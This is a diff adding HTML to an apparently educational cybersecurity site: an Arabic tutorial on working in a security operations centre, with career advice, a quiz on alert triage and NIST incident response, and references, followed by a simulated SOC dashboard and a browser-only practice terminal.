+                <p>يصف إصدار 2025 من دليل NIST للاستجابة للحوادث الاستجابةَ كجزء من إدارة المخاطر الشاملة، وينظّم توصياته حول الوظائف الست لإطار NIST للأمن السيبراني 2.0: الحوكمة، والتعرّف، والحماية، والكشف، والاستجابة، والتعافي. وتبقى الدورة ذات المراحل الأربع أعلاه طريقة واضحة لتعلّم العملية.</p>
+              </div>
+            </details>
+
+            <section class="t-sec">
+              <h2 id="ar-career"><span class="t-num">12</span>كيف تصبح محلل SOC</h2>
+              <p>مركز العمليات الأمنية من أكثر بوابات الدخول شيوعاً إلى مجال الأمن السيبراني. والمسار المعتاد: محلل مستوى 1، ثم مستجيب للحوادث، ثم صائد تهديدات أو مهندس كشف أو قائد فريق.</p>
+              <ul class="t-list">
+                <li><strong>المهارات</strong>: الشبكات (راجع <a class="text-link" href="network-lab.html">مختبر الشبكات</a>)، وسجلات ويندوز ولينكس، ولغة استعلام في SIEM، وأساسيات البرمجة النصية، والكتابة الواضحة.</li>
+                <li><strong>الشهادات</strong>: CompTIA Security+ و CySA+، وشهادة BTL1 من Security Blue Team، و GIAC GCIH، وشهادات الشركات مثل Microsoft SC-200 أو Splunk Core Certified User.</li>
+                <li><strong>التدريب</strong>: مسارات SOC في TryHackMe، و LetsDefend، و CyberDefenders، و Blue Team Labs Online، وبيانات "Boss of the SOC" المجانية من Splunk.</li>
+              </ul>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-summary"><span class="t-num">13</span>الخلاصة</h2>
+              <ul class="t-takeaways">
+                <li>مركز العمليات الأمنية يراقب ويكشف ويحقق ويستجيب على مدار الساعة.</li>
+                <li>لا تستطيع كشف ما لا تسجّله: اجمع المصادر الصحيحة، وزامن الساعات، واحتفظ بالسجلات مدة كافية.</li>
+                <li>الـ SIEM يجمع ويربط، والـ EDR يرى الأجهزة ويعزلها، والـ SOAR يؤتمت أدلة الإجراءات.</li>
+                <li>اكشف السلوك <bdi class="t-en">(TTPs)</bdi>، لا البصمات وعناوين IP فقط التي يغيّرها المهاجم بسهولة.</li>
+                <li>افرز بطريقة ثابتة، ووثّق كل قرار، واضبط القواعد لمحاربة إرهاق التنبيهات.</li>
+                <li>استجب بالترتيب: التحضير، ثم الكشف والتحليل، ثم الاحتواء والتعافي، ثم التعلّم.</li>
+              </ul>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-quiz"><span class="t-num">14</span>اختبر نفسك</h2>
+              <div class="t-quiz">
+                <div class="t-q" data-answer="0">
+                  <p class="t-q-text">1. من يراجع التنبيهات الجديدة أولاً عادةً ويقرر هل يصعّدها؟</p>
+                  <div class="t-q-options"><button type="button">محلل الفرز في المستوى 1</button><button type="button">صائد التهديدات في المستوى 3</button><button type="button">مدير المركز</button><button type="button">الفريق الأحمر</button></div>
+                  <p class="t-q-explain" hidden>محللو المستوى 1 يعملون على قائمة التنبيهات: يتحققون، ويضيفون السياق، ويغلقون الإنذارات الكاذبة، ويصعّدون الحوادث الحقيقية.</p>
+                </div>
+                <div class="t-q" data-answer="2">
+                  <p class="t-q-text">2. انطلق تنبيه، لكن التحقيق أظهر أنه مهمة إدارية عادية. ما تصنيفه؟</p>
+                  <div class="t-q-options"><button type="button">إيجابي صحيح</button><button type="button">سلبي صحيح</button><button type="button">إيجابي كاذب</button><button type="button">سلبي كاذب</button></div>
+                  <p class="t-q-explain" hidden>التنبيه الذي ينطلق بسبب نشاط غير ضار هو إيجابي كاذب، وتكراره علامة على أن القاعدة تحتاج إلى ضبط.</p>
+                </div>
+                <div class="t-q" data-answer="1">
+                  <p class="t-q-text">3. ماذا يسجّل حدث الأمان رقم 4625 في ويندوز؟</p>
+                  <div class="t-q-options"><button type="button">تسجيل دخول ناجح</button><button type="button">تسجيل دخول فاشل</button><button type="button">مسح سجل الأمان</button><button type="button">إنشاء عملية جديدة</button></div>
+                  <p class="t-q-explain" hidden>الحدث 4625 دخول فاشل، و4624 دخول ناجح. وكثير من أحداث 4625 يليها 4624 قد يعني أن كلمة المرور خُمّنت.</p>
+                </div>
+                <div class="t-q" data-answer="3">
+                  <p class="t-q-text">4. حسب هرم الألم، كشف أي مؤشر يؤلم المهاجمين أكثر؟</p>
+                  <div class="t-q-options"><button type="button">بصمات الملفات</button><button type="button">عناوين IP</button><button type="button">أسماء النطاقات</button><button type="button">الأساليب والتقنيات (TTPs)</button></div>
+                  <p class="t-q-explain" hidden>البصمات والعناوين والنطاقات رخيصة التغيير، أما الأساليب والتقنيات والإجراءات فهي طريقة عمل المهاجم، وكشفها يجبره على جهد حقيقي.</p>
+                </div>
+                <div class="t-q" data-answer="1">
+                  <p class="t-q-text">5. في دورة NIST، ما المرحلة التي تأتي مباشرة بعد "الكشف والتحليل"؟</p>
+                  <div class="t-q-options"><button type="button">التحضير</button><button type="button">الاحتواء والإزالة والتعافي</button><button type="button">ما بعد الحادثة</button><button type="button">اختبار الاختراق</button></div>
+                  <p class="t-q-explain" hidden>بعد تأكيد الحادثة وفهمها، يحتويها الفريق ويُخرج المهاجم ويستعيد الأنظمة، ثم يراجع الدروس المستفادة.</p>
+                </div>
+                <p class="t-quiz-score" aria-live="polite"></p>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-refs"><span class="t-num">15</span>مصادر موثوقة</h2>
+              <ul class="t-refs" dir="ltr">
+                <li><a href="https://csrc.nist.gov/pubs/sp/800/61/r2/final" target="_blank" rel="noopener noreferrer">NIST SP 800-61 Rev. 2: Computer Security Incident Handling Guide</a></li>
+                <li><a href="https://csrc.nist.gov/pubs/sp/800/61/r3/final" target="_blank" rel="noopener noreferrer">NIST SP 800-61 Rev. 3: Incident Response Recommendations (2025)</a></li>
+                <li><a href="https://csrc.nist.gov/pubs/sp/800/92/final" target="_blank" rel="noopener noreferrer">NIST SP 800-92: Guide to Computer Security Log Management</a></li>
+                <li><a href="https://www.rfc-editor.org/rfc/rfc3227" target="_blank" rel="noopener noreferrer">RFC 3227: Guidelines for Evidence Collection and Archiving</a></li>
+                <li><a href="https://attack.mitre.org/" target="_blank" rel="noopener noreferrer">MITRE ATT&amp;CK</a></li>
+                <li><a href="https://github.com/SigmaHQ/sigma" target="_blank" rel="noopener noreferrer">SigmaHQ: Sigma detection rules</a></li>
+                <li><a href="https://detect-respond.blogspot.com/2013/03/the-pyramid-of-pain.html" target="_blank" rel="noopener noreferrer">David Bianco: The Pyramid of Pain</a></li>
+                <li><a href="https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4625" target="_blank" rel="noopener noreferrer">Microsoft Learn: Event 4625, an account failed to log on</a></li>
+                <li><a href="https://documentation.wazuh.com/" target="_blank" rel="noopener noreferrer">Wazuh documentation (open-source SIEM and XDR)</a></li>
+                <li><a href="https://www.misp-project.org/" target="_blank" rel="noopener noreferrer">MISP threat intelligence platform</a></li>
+              </ul>
+            </section>
+          </div>
+
+          <!-- Shared footer of the topic (translated with data-i18n) -->
+          <div class="t-actions">
+            <button type="button" class="btn btn-outline" data-open-quiz="soc"><i class="bi bi-patch-question" aria-hidden="true"></i><span data-i18n="topic.fullQuiz">Take the full course quiz</span></button>
+          </div>
+          <nav class="t-pager" data-i18n-aria="topic.pager" aria-label="Topics">
+            <a href="tools.html" class="t-pager-link prev"><span data-i18n="topic.prev">Previous</span><strong data-i18n="nav.tools">Cyber Tools</strong></a>
+            <a href="ctf.html" class="t-pager-link next"><span data-i18n="topic.nextStep">Next step</span><strong data-i18n="nav.ctf">CTF Challenges</strong></a>
+          </nav>
+        </article>
+      </div>
+    </div>
+
+    <!-- ===================== DASHBOARD ===================== -->
+    <section id="dashboard" class="section section-alt" aria-labelledby="soc-mod-title">
+      <div class="container">
+        <header class="section-head reveal" id="soc-dashboard">
+          <span class="section-kicker" data-i18n="socp.modKicker">Live simulation</span>
+          <h2 class="section-title" id="soc-mod-title" data-i18n="socp.modTitle">Inside the SOC simulator</h2>
+          <p class="section-sub" data-i18n="socp.modSub">A demo dashboard with simulated metrics, charts and a live event feed, followed by a safe practice terminal.</p>
+        </header>
+
+        <div class="dash-top reveal">
+          <span class="demo-badge"><i class="bi bi-info-circle" aria-hidden="true"></i><span data-i18n="dash.demo">Demo data · Simulated</span></span>
+          <p class="dash-note" data-i18n="dash.demoNote">All values and events on this dashboard are randomly generated.</p>
+          <span class="dash-date"><i class="bi bi-clock" aria-hidden="true"></i> <span id="dash-date">—</span></span>
+          <button type="button" class="btn btn-outline btn-sm" id="feed-toggle" aria-pressed="false"><i class="bi bi-pause-fill" aria-hidden="true"></i><span data-i18n="dash.pause">Pause feed</span></button>
+        </div>
+
+        <div class="dash-grid">
+          <h3 class="dash-heading reveal"><i class="bi bi-speedometer2" aria-hidden="true"></i><span data-i18n="dash.overview">Security Overview</span></h3>
+
+          <article class="panel kpi reveal" style="--d:0ms">
+            <div class="kpi-head"><span class="kpi-icon"><i class="bi bi-shield-check" aria-hidden="true"></i></span><span data-i18n="dash.score">Security Score</span></div>
+            <div class="kpi-value"><span id="kpi-score" data-count="94">0</span><small>/100</small></div>
+            <div class="kpi-foot up"><i class="bi bi-arrow-up-right" aria-hidden="true"></i><span>+2.4%</span><span class="kpi-sub" data-i18n="dash.vsLast">vs last week</span></div>
+            <div class="kpi-bar" aria-hidden="true"><span style="--w:94%"></span></div>
+          </article>
+
+          <article class="panel kpi reveal" style="--d:80ms">
+            <div class="kpi-head"><span class="kpi-icon blue"><i class="bi bi-shield-x" aria-hidden="true"></i></span><span data-i18n="dash.blocked">Threats Blocked</span></div>
+            <div class="kpi-value"><span id="kpi-blocked" data-count="12847">0</span></div>
+            <div class="kpi-foot up"><i class="bi bi-arrow-up-right" aria-hidden="true"></i><span>+<span id="kpi-today">318</span></span><span class="kpi-sub" data-i18n="dash.today">today</span></div>
+            <div class="kpi-bar blue" aria-hidden="true"><span style="--w:78%"></span></div>
+          </article>
+
+          <article class="panel kpi reveal" style="--d:160ms">
+            <div class="kpi-head"><span class="kpi-icon red"><i class="bi bi-bell" aria-hidden="true"></i></span><span data-i18n="dash.alerts">Active Alerts</span></div>
+            <div class="kpi-value"><span id="kpi-alerts" data-count="23">0</span></div>
+            <div class="kpi-foot warn"><i class="bi bi-exclamation-circle" aria-hidden="true"></i><span>5</span><span class="kpi-sub" data-i18n="dash.needReview">need review</span></div>
+            <div class="kpi-bar red" aria-hidden="true"><span style="--w:23%"></span></div>
+          </article>
+
+          <article class="panel kpi reveal" style="--d:240ms">
+            <div class="kpi-head"><span class="kpi-icon"><i class="bi bi-hdd-stack" aria-hidden="true"></i></span><span data-i18n="dash.online">Systems Online</span></div>
+            <div class="kpi-value"><span id="kpi-online" data-count="148">0</span><small>/150</small></div>
+            <div class="kpi-foot"><i class="bi bi-tools" aria-hidden="true"></i><span>2</span><span class="kpi-sub" data-i18n="dash.inMaint">in maintenance</span></div>
+            <div class="kpi-bar" aria-hidden="true"><span style="--w:98%"></span></div>
+          </article>
+
+          <article class="panel span-8 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-activity" aria-hidden="true"></i><span data-i18n="dash.traffic">Network Traffic (Mbps)</span></h3>
+              <span class="live-tag"><span class="live-dot" aria-hidden="true"></span><span data-i18n="dash.live">Live demo</span></span>
+            </header>
+            <div class="chart-box"><canvas id="chart-traffic" role="img" aria-label="Simulated network traffic line chart"></canvas></div>
+          </article>
+
+          <article class="panel span-4 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-pie-chart" aria-hidden="true"></i><span data-i18n="dash.categories">Threat Categories</span></h3>
+            </header>
+            <div class="chart-box"><canvas id="chart-categories" role="img" aria-label="Simulated threat categories doughnut chart"></canvas></div>
+          </article>
+
+          <article class="panel span-7 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-bar-chart" aria-hidden="true"></i><span data-i18n="dash.stats">Threat Statistics · 7 days</span></h3>
+            </header>
+            <div class="chart-box"><canvas id="chart-stats" role="img" aria-label="Simulated weekly threat statistics bar chart"></canvas></div>
+          </article>
+
+          <article class="panel span-5 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-lightning" aria-hidden="true"></i><span data-i18n="dash.events">Security Events</span></h3>
+              <span class="live-tag"><span class="live-dot" aria-hidden="true"></span>LIVE</span>
+            </header>
+            <ul class="event-feed" id="event-feed" aria-live="off"></ul>
+          </article>
+
+          <article class="panel span-4 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-router" aria-hidden="true"></i><span data-i18n="dash.network">Network Status</span></h3>
+            </header>
+            <ul class="status-list" id="net-status"></ul>
+          </article>
+
+          <article class="panel span-4 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-cpu" aria-hidden="true"></i><span data-i18n="dash.monitoring">System Monitoring</span></h3>
+            </header>
+            <div id="sys-monitor"></div>
+            <div class="uptime"><span data-i18n="dash.uptime">Uptime</span><strong id="uptime" dir="ltr">—</strong></div>
+          </article>
+
+          <article class="panel span-4 reveal">
+            <header class="panel-head">
+              <h3 class="panel-title"><i class="bi bi-journal-code" aria-hidden="true"></i><span data-i18n="dash.logs">Activity Logs</span></h3>
+            </header>
+            <div class="log-box" id="activity-log" dir="ltr"></div>
+          </article>
+        </div>
+      </div>
+    </section>
+
+    <!-- ===================== TERMINAL SIMULATOR ===================== -->
+    <section id="terminal" class="section" aria-labelledby="term-title">
+      <div class="container">
+        <header class="section-head reveal">
+          <span class="section-kicker" data-i18n="term.kicker">09 // Hands-on</span>
+          <h2 class="section-title" id="term-title" data-i18n="term.title">Terminal Simulator</h2>
+          <p class="section-sub" data-i18n="term.sub">A safe, browser-only Linux-style shell.</p>
+        </header>
+
+        <div class="terminal sim-terminal reveal" dir="ltr">
+          <div class="term-bar">
+            <span class="term-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+            <span class="term-title">guest@mhk-lab: ~</span>
+            <span class="term-badge">SIMULATED</span>
+          </div>
+          <div class="term-body" id="term-body">
+            <div class="term-output" id="term-output" role="log" aria-live="polite"></div>
+            <form class="term-input-line" id="term-form" autocomplete="off">
+              <span class="prompt" aria-hidden="true"><span class="t-prompt">guest@mhk-lab</span><span class="t-muted">:</span><span class="t-path">~</span><span class="t-muted">$</span></span>
+              <input type="text" id="term-input" spellcheck="false" autocapitalize="off" autocomplete="off" data-i18n-aria="term.input" aria-label="Terminal command input">
+            </form>
+          </div>
+        </div>
+        <div class="term-chips reveal">
+          <span data-i18n="term.try">Try:</span>
+          <button type="button" class="term-chip" data-cmd="help">help</button>
+          <button type="button" class="term-chip" data-cmd="about">about</button>
+          <button type="button" class="term-chip" data-cmd="ls">ls</button>
+          <button type="button" class="term-chip" data-cmd="cat ports.txt">cat ports.txt</button>
+          <button type="button" class="term-chip" data-cmd="scan lab.local">scan lab.local</button>
+          <button type="button" class="term-chip" data-cmd="tip">tip</button>
+          <button type="button" class="term-chip" data-cmd="date">date</button>
+          <button type="button" class="term-chip" data-cmd="clear">clear</button>
+        </div>
+      </div>
+    </section>
